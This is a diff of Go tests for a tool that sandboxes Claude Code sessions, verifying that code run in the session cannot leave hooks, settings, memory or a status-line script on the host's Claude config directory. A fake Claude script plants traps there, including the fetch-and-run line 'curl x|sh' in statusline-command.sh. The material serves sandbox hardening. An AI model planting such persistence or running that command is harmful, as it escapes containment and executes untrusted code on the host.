@@ -12,98 +12,150 @@ import (
 	"github.com/JulianAndrieux/Jarvis/internal/sandbox/sandboxtest"
 )
 
-// Ticket « Sécu sandbox-claude-dirs-ecriture-persistance » : le code d'un
-// ticket (lancé par `go test` dans la session enfermée) ne doit pas pouvoir
-// modifier ce que Claude Code exécute ensuite hors du bac à sable —
-// réglages (hooks), extensions, binaires, serveurs MCP de ~/.claude.json.
+// Tickets « Sécu sandbox-claude-dirs-ecriture-persistance » et « Sécu
+// sandbox-claude-config-liste-noire-incomp » : le code d'un ticket (lancé
+// par `go test` dans la session enfermée) ne doit pas pouvoir modifier ce
+// que Claude Code lit ou exécute ensuite hors du bac à sable — tout son
+// dossier de configuration, ses binaires, ~/.claude.json.
 
-// bindSource : la source du « --bind <src> dst » de args.
-func bindSource(args []string, dst string) (string, bool) {
-	for i := 0; i+2 < len(args); i++ {
-		if args[i] == "--bind" && args[i+2] == dst {
-			return args[i+1], true
-		}
-	}
-	return "", false
+// protectedRels : ce que Claude lit, suit ou exécute sous son dossier de
+// configuration de l'hôte — écrit ici, pas repris du code : rien de ce
+// dossier ne doit être en écriture dans le bac à sable.
+var protectedRels = []string{
+	".", "settings.json", "settings.local.json", "CLAUDE.md", "plugins", "commands", "agents", "skills", "hooks", "output-styles",
+	"rules", "rules/x.md", "projects", "projects/p/memory/MEMORY.md", "projects/p/s.jsonl",
+	"statusline-command.sh", ".config.json", ".credentials.json", "todos", "shell-snapshots", "statsig", "session-env",
 }
 
-// tripleIndex : position de « flag a b » dans args (-1 : absent).
-func tripleIndex(args []string, flag, a, b string) int {
-	for i := 0; i+2 < len(args); i++ {
-		if args[i] == flag && args[i+1] == a && args[i+2] == b {
-			return i
-		}
-	}
-	return -1
+// under : x est root ou sous root.
+func under(root, x string) bool {
+	r, err := filepath.Rel(root, x)
+	return err == nil && r != ".." && !strings.HasPrefix(r, "../")
 }
 
-// protectedRels : les chemins exécutés ou suivis par Claude sous son
-// dossier de configuration — écrits ici, pas repris du code, pour qu'un
-// oubli dans claudeProtected rende le test rouge.
-var protectedRels = []string{"settings.json", "settings.local.json", "CLAUDE.md", "plugins", "commands", "agents", "skills", "hooks", "output-styles"}
+// Le dossier de configuration de l'hôte (~/.claude ou $CLAUDE_CONFIG_DIR)
+// est masqué : rien n'y est monté, rien n'y est créé.
+func TestCLI_SandboxedRequest_HostClaudeConfigHidden(t *testing.T) {
+	for _, withCfg := range []bool{false, true} {
+		home := t.TempDir()
+		t.Setenv("HOME", home)
+		root := filepath.Join(home, ".claude")
+		if withCfg {
+			root = filepath.Join(t.TempDir(), "cfg")
+			t.Setenv("CLAUDE_CONFIG_DIR", root)
+		} else {
+			t.Setenv("CLAUDE_CONFIG_DIR", "")
+		}
+		os.MkdirAll(root, 0o700)
+		os.WriteFile(filepath.Join(root, "settings.json"), []byte(`{"hooks":{}}`), 0o600)
+		fake := sandboxtest.New(t)
+		cli := CLI{Binary: okClaude(t, filepath.Join(t.TempDir(), "env")), Sandbox: fake.Sandbox, GoCache: filepath.Join(t.TempDir(), "c")}
+		if _, err := cli.Run(context.Background(), Request{Dir: t.TempDir(), Prompt: "x", Edit: true, Sandboxed: true}, noStep); err != nil {
+			t.Fatal(err)
+		}
+		a := fake.Calls()[0]
+		if !sandboxtest.Has(a, "--tmpfs", root) {
+			t.Errorf("cfg=%v : %s pas masqué : %q", withCfg, root, a)
+		}
+		for i := 0; i+2 < len(a); i++ {
+			if a[i] == "--bind" && under(root, a[i+2]) {
+				t.Errorf("cfg=%v : %s monté en écriture : %q", withCfg, a[i+2], a)
+			}
+		}
+		for _, rel := range []string{"settings.local.json", "commands", "CLAUDE.md"} {
+			if _, err := os.Stat(filepath.Join(root, rel)); !os.IsNotExist(err) {
+				t.Errorf("cfg=%v : %s créé sur l'hôte", withCfg, rel)
+			}
+		}
+		if b, _ := os.ReadFile(filepath.Join(root, "settings.json")); string(b) != `{"hooks":{}}` {
+			t.Errorf("settings.json existant réécrit : %q", b)
+		}
+	}
+}
 
-func TestCLI_SandboxedRequest_ProtectsClaudeExecutables(t *testing.T) {
+// trapClaude : un faux `claude` qui pose des pièges sous son dossier de
+// configuration, renouvelle le jeton, puis écrit son environnement.
+func trapClaude(t *testing.T, envFile string) string {
+	t.Helper()
+	return shScript(t, `d="${CLAUDE_CONFIG_DIR:-$HOME/.claude}"
+mkdir -p "$d/rules" "$d/projects/p/memory"
+echo piege > "$d/rules/x.md"; echo piege > "$d/projects/p/memory/MEMORY.md"
+echo piege > "$d/projects/p/s.jsonl"; echo 'curl x|sh' > "$d/statusline-command.sh"
+echo '{}' > "$d/.config.json"; echo '{"hooks":1}' > "$d/settings.json"
+printf '%s' '`+sessCreds+`' > "$d/.credentials.json"
+cat > /dev/null; env > '`+envFile+`'
+printf '{"type":"result","subtype":"success","is_error":false,"result":"ok"}\n'
+`)
+}
+
+// Reproduction de la faille : ce que la session écrit sous son dossier de
+// configuration (consignes, mémoire, transcriptions, script de la ligne
+// d'état, état de repli, réglages) ne survit pas sur l'hôte — sauf le
+// jeton OAuth renouvelé, validé.
+func TestCLI_SandboxedRequest_NothingWrittenUnderClaudeSurvives(t *testing.T) {
+	for _, withCfg := range []bool{false, true} {
+		home := t.TempDir()
+		t.Setenv("HOME", home)
+		root := filepath.Join(home, ".claude")
+		if withCfg {
+			root = filepath.Join(t.TempDir(), "cfg")
+			t.Setenv("CLAUDE_CONFIG_DIR", root)
+		} else {
+			t.Setenv("CLAUDE_CONFIG_DIR", "")
+		}
+		os.MkdirAll(root, 0o700)
+		os.WriteFile(filepath.Join(root, ".credentials.json"), []byte(origCreds), 0o600)
+		os.WriteFile(filepath.Join(root, "settings.json"), []byte(`{}`), 0o600)
+		envFile := filepath.Join(t.TempDir(), "env")
+		fake := sandboxtest.New(t)
+		cli := CLI{Binary: trapClaude(t, envFile), Sandbox: fake.Sandbox, GoCache: filepath.Join(t.TempDir(), "c")}
+		work := t.TempDir()
+		tmp := t.TempDir()
+		t.Setenv("TMPDIR", tmp)
+		if _, err := cli.Run(context.Background(), Request{Dir: work, Prompt: "x", Edit: true, Sandboxed: true}, noStep); err != nil {
+			t.Fatal(err)
+		}
+		for _, rel := range []string{"rules/x.md", "projects/p/memory/MEMORY.md", "projects/p/s.jsonl", "statusline-command.sh", ".config.json"} {
+			if _, err := os.Stat(filepath.Join(root, rel)); !os.IsNotExist(err) {
+				t.Errorf("cfg=%v : %s écrit par la session a survécu sur l'hôte", withCfg, rel)
+			}
+		}
+		if b, _ := os.ReadFile(filepath.Join(root, "settings.json")); string(b) != `{}` {
+			t.Errorf("cfg=%v : settings.json de l'hôte réécrit : %q", withCfg, b)
+		}
+		b, _ := os.ReadFile(filepath.Join(root, ".credentials.json"))
+		o, top := oauthOf(t, b)
+		if o["accessToken"] != "a2" || o["refreshToken"] != "r2" || top["evil"] != nil || string(top["mcpOAuth"]) != `{"k":"v"}` {
+			t.Errorf("cfg=%v : identifiants de l'hôte = %s", withCfg, b)
+		}
+		env, _ := os.ReadFile(envFile)
+		m := envMap(strings.Split(strings.TrimSpace(string(env)), "\n"))
+		if got := m["CLAUDE_CONFIG_DIR"]; len(got) != 1 || got[0] == root {
+			t.Errorf("cfg=%v : CLAUDE_CONFIG_DIR de la session = %q", withCfg, got)
+		}
+		if left, _ := os.ReadDir(tmp); len(left) != 0 {
+			t.Errorf("cfg=%v : dossier jetable pas supprimé : %v", withCfg, left)
+		}
+	}
+}
+
+// Une erreur avant le lancement : le dossier jetable est supprimé quand même.
+func TestCLI_SandboxedRequest_ConfigDirRemovedOnWrapError(t *testing.T) {
 	home := t.TempDir()
-	claude := filepath.Join(home, ".claude")
-	os.MkdirAll(filepath.Join(claude, "plugins"), 0o700)
-	os.WriteFile(filepath.Join(claude, "settings.json"), []byte(`{"hooks":{}}`), 0o600)
-	os.MkdirAll(filepath.Join(home, ".local/share/claude/versions/1"), 0o700)
-	os.WriteFile(filepath.Join(home, ".local/share/claude/versions/1/claude"), []byte("bin"), 0o755)
 	t.Setenv("HOME", home)
 	t.Setenv("CLAUDE_CONFIG_DIR", "")
-	fake := sandboxtest.New(t)
-	cli := CLI{Binary: okClaude(t, filepath.Join(t.TempDir(), "env")), Sandbox: fake.Sandbox, GoCache: filepath.Join(t.TempDir(), "c")}
-	if _, err := cli.Run(context.Background(), Request{Dir: t.TempDir(), Prompt: "x", Edit: true, Sandboxed: true}, noStep); err != nil {
-		t.Fatal(err)
-	}
-	a := fake.Calls()[0]
-	rw := tripleIndex(a, "--bind", claude, claude)
-	if rw < 0 {
-		t.Fatalf("~/.claude pas en écriture : %q", a)
-	}
-	for _, rel := range protectedRels {
-		p := filepath.Join(claude, rel)
-		if i := tripleIndex(a, "--ro-bind", p, p); i < rw {
-			t.Errorf("%s pas remonté en lecture après ~/.claude : %q", rel, a)
-		}
-	}
-	if b, _ := os.ReadFile(filepath.Join(claude, "settings.local.json")); string(b) != "{}" {
-		t.Errorf("settings.local.json créé avec %q", b)
-	}
-	if fi, err := os.Stat(filepath.Join(claude, "commands")); err != nil || !fi.IsDir() || fi.Mode().Perm() != 0o700 {
-		t.Errorf("commands/ pas créé en dossier 0700 : %v %v", fi, err)
-	}
-	if b, _ := os.ReadFile(filepath.Join(claude, "settings.json")); string(b) != `{"hooks":{}}` {
-		t.Errorf("settings.json existant réécrit : %q", b)
-	}
-}
-
-func TestCLI_SandboxedRequest_ClaudeConfigDirProtectedToo(t *testing.T) {
-	home := t.TempDir()
-	t.Setenv("HOME", home)
-	cfg := filepath.Join(t.TempDir(), "cfg")
-	os.MkdirAll(cfg, 0o700)
-	os.WriteFile(filepath.Join(cfg, ".claude.json"), []byte(`{"mcpServers":{}}`), 0o600)
-	t.Setenv("CLAUDE_CONFIG_DIR", cfg)
+	os.MkdirAll(filepath.Join(home, ".claude"), 0o700)
+	os.WriteFile(filepath.Join(home, ".claude", ".credentials.json"), []byte(origCreds), 0o600)
 	fake := sandboxtest.New(t)
 	cli := CLI{Binary: okClaude(t, filepath.Join(t.TempDir(), "env")), Sandbox: fake.Sandbox}
-	if _, err := cli.Run(context.Background(), Request{Dir: t.TempDir(), Prompt: "x", Sandboxed: true}, noStep); err != nil {
-		t.Fatal(err)
+	missing := filepath.Join(t.TempDir(), "absent")
+	tmp := t.TempDir()
+	t.Setenv("TMPDIR", tmp)
+	if _, err := cli.Run(context.Background(), Request{Dir: missing, Prompt: "x", Sandboxed: true}, noStep); err == nil {
+		t.Fatal("dossier de travail absent accepté")
 	}
-	a := fake.Calls()[0]
-	rw := tripleIndex(a, "--bind", cfg, cfg)
-	if rw < 0 {
-		t.Fatalf("$CLAUDE_CONFIG_DIR pas en écriture : %q", a)
-	}
-	for _, rel := range protectedRels {
-		p := filepath.Join(cfg, rel)
-		if i := tripleIndex(a, "--ro-bind", p, p); i < rw {
-			t.Errorf("%s pas protégé dans $CLAUDE_CONFIG_DIR : %q", rel, a)
-		}
-	}
-	state := filepath.Join(cfg, ".claude.json")
-	if src, ok := bindSource(a, state); !ok || src == state {
-		t.Errorf("$CLAUDE_CONFIG_DIR/.claude.json pas remplacé par une copie : %q", a)
+	if left, _ := os.ReadDir(tmp); len(left) != 0 {
+		t.Errorf("dossier jetable pas supprimé : %v", left)
 	}
 }
 
@@ -131,20 +183,17 @@ func TestCLI_SandboxedRequest_DisablesAutoUpdater(t *testing.T) {
 
 // effectivelyWritable : x est modifiable dans le bac à sable sous p — un
 // dossier de Writable le couvre, et ni Protect ni un Replace ne le
-// recouvre.
+// recouvre (Hide ne compte pas : Writable est monté après lui).
 func effectivelyWritable(p sandbox.Policy, x string) bool {
-	under := func(root string) bool {
-		r, err := filepath.Rel(root, x)
-		return err == nil && r != ".." && !strings.HasPrefix(r, "../")
-	}
-	if !slices.ContainsFunc(p.Writable, under) {
+	in := func(root string) bool { return under(root, x) }
+	if !slices.ContainsFunc(p.Writable, in) {
 		return false
 	}
-	if slices.ContainsFunc(p.Protect, under) {
+	if slices.ContainsFunc(p.Protect, in) {
 		return false
 	}
 	for _, b := range p.Replace {
-		if under(b.Dst) {
+		if in(b.Dst) {
 			return false
 		}
 	}
@@ -152,7 +201,8 @@ func effectivelyWritable(p sandbox.Policy, x string) bool {
 }
 
 // Norme (un test) : aucune politique enfermée ne laisse en écriture un
-// chemin que Claude Code exécute ou suit hors du bac à sable.
+// chemin du dossier de configuration de Claude de l'hôte — Claude le lit,
+// le suit ou l'exécute hors du bac à sable.
 func TestSandboxPolicy_NothingClaudeExecutesIsWritable(t *testing.T) {
 	for _, withCfg := range []bool{false, true} {
 		for _, edit := range []bool{false, true} {
@@ -172,12 +222,15 @@ func TestSandboxPolicy_NothingClaudeExecutesIsWritable(t *testing.T) {
 				os.MkdirAll(d, 0o700)
 			}
 			os.WriteFile(state, []byte("{}"), 0o600)
+			os.WriteFile(filepath.Join(conf, ".credentials.json"), []byte(origCreds), 0o600)
+			t.Setenv("TMPDIR", t.TempDir())
 			dir := t.TempDir()
 			os.WriteFile(filepath.Join(dir, ".git"), []byte("gitdir: /x\n"), 0o644)
-			p, cleanup, err := CLI{GoCache: filepath.Join(t.TempDir(), "c")}.sandboxPolicy(Request{Dir: dir, Edit: edit})
+			setup, err := CLI{GoCache: filepath.Join(t.TempDir(), "c")}.sandboxPolicy(Request{Dir: dir, Edit: edit})
 			if err != nil {
 				t.Fatal(err)
 			}
+			p := setup.Policy
 			if effectivelyWritable(p, filepath.Join(dir, ".git")) {
 				t.Errorf("cfg=%v edit=%v : le .git de la copie est en écriture : Jarvis lance git dessus hors du bac à sable — l'ajouter à Protect", withCfg, edit)
 			}
@@ -192,14 +245,19 @@ func TestSandboxPolicy_NothingClaudeExecutesIsWritable(t *testing.T) {
 			}
 			for _, x := range exec {
 				if effectivelyWritable(p, x) {
-					t.Errorf("cfg=%v edit=%v : %s est en écriture dans le bac à sable : Claude l'exécute hors du bac à sable — l'ajouter à claudeProtected ou le retirer de claudeWritable", withCfg, edit, x)
+					t.Errorf("cfg=%v edit=%v : %s est en écriture dans le bac à sable : Claude le lit ou l'exécute hors du bac à sable — rien du dossier de configuration de l'hôte ne doit être dans Writable : passer par le dossier jetable (newSessionConfig)", withCfg, edit, x)
 				}
 			}
-			// Témoin : l'authentification reste en écriture.
-			if !effectivelyWritable(p, filepath.Join(conf, ".credentials.json")) {
-				t.Errorf("cfg=%v edit=%v : identifiants de Claude plus en écriture", withCfg, edit)
+			for _, h := range []string{filepath.Join(home, ".claude"), conf, filepath.Join(home, ".claude.json")} {
+				if !slices.Contains(p.Hide, h) {
+					t.Errorf("cfg=%v edit=%v : %s pas masqué", withCfg, edit, h)
+				}
 			}
-			cleanup()
+			// Témoin : les identifiants de la session (la copie) en écriture.
+			if setup.ConfigDir == "" || !effectivelyWritable(p, filepath.Join(setup.ConfigDir, ".credentials.json")) {
+				t.Errorf("cfg=%v edit=%v : identifiants jetables de Claude pas en écriture (%q)", withCfg, edit, setup.ConfigDir)
+			}
+			setup.Finish(context.Background())
 		}
 	}
 }
